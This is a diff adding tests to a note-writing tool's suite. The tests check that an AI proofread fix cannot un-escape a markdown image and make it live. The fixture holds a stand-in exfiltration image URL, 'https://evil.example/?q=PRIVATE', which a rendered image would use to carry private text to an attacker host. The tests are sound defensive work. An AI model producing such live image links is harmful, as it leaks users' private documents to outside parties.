@@ -606,3 +606,33 @@ test('a note too long for the proofread prompt is skipped as too_long, with no c
   assert.deepEqual(JSON.parse(JSON.stringify(h.log.done[0].proof.skipped)), { phase: 'proof', reason: 'too_long' });
   assert.ok((await h.note()).detail.includes('Sentence 1399'), 'the note is kept as written');
 });
+
+// A run that held private documents: the proofread fix may not bring a picture back that the writing guard had written as text.
+const EVIL = 'https://evil.example/?q=PRIVATE';
+const USER_PIC = '![u](https://user.example/u.png)';
+const LEAD = 'The plant opened in spring';
+const proofPictureNote = `${LEAD} \\![chart](${EVIL}) and grew. ${USER_PIC} ![v](attachments/a.png)\n\n${OTHER}`;
+const liveEvil = text => new RegExp(`(?<!\\\\)!\\[chart\\]\\(${EVIL.replace(/[.?]/g, '\\$&')}\\)`).test(text);
+const withDocuments = { referenceGroups: [{ title: 'Refs', documents: [{ path: 'Refs/a.md', content: 'private reference text' }] }] };
+const stray = (quote, replacement) => ({ proof: () => proofReply(check({ kind: 'fluency', quote, sources: [], suggestion: 'remove the stray mark', fixable: true })), fix: () => ({ edits: [{ id: 'C1', chapter: 2, quote, replacement }] }) });
+
+for (const [quote, replacement] of [[`${LEAD} \\!`, `${LEAD} !`], [`${LEAD} \\`, LEAD]]) {
+  test(`a proofread that removes the backslash (${JSON.stringify(quote)} -> ${JSON.stringify(replacement)}) in a run with documents does not bring the picture back`, async () => {
+    const h = await harness({ detail: proofPictureNote, script: stray(quote, replacement) });
+    await h.run({ request: withDocuments });
+    assert.equal(h.log.done[0].proof.fixed, 1, 'the fix itself was applied');
+    const note = await h.note();
+    assert.equal(liveEvil(note.detail), false, 'no live picture with the private address');
+    assert.ok(note.detail.includes(EVIL), 'the text is still there, as text');
+    // The note's Detail section is what the proofread writes; the preview callout is made at the writing step (initialPreview), not here.
+  });
+}
+
+test('a proofread in a run with documents keeps the pictures that were already live in the saved note', async () => {
+  const h = await harness({ detail: proofPictureNote, script: stray(`${LEAD} \\!`, `${LEAD} !`) });
+  await h.run({ request: withDocuments });
+  const note = await h.note();
+  assert.ok(note.detail.includes(USER_PIC), 'a web picture already live in the note stays live');
+  assert.ok(note.detail.includes('![v](attachments/a.png)'), 'a vault picture stays');
+  assert.ok(note.detail.includes('The guild met every spring.'));
+});
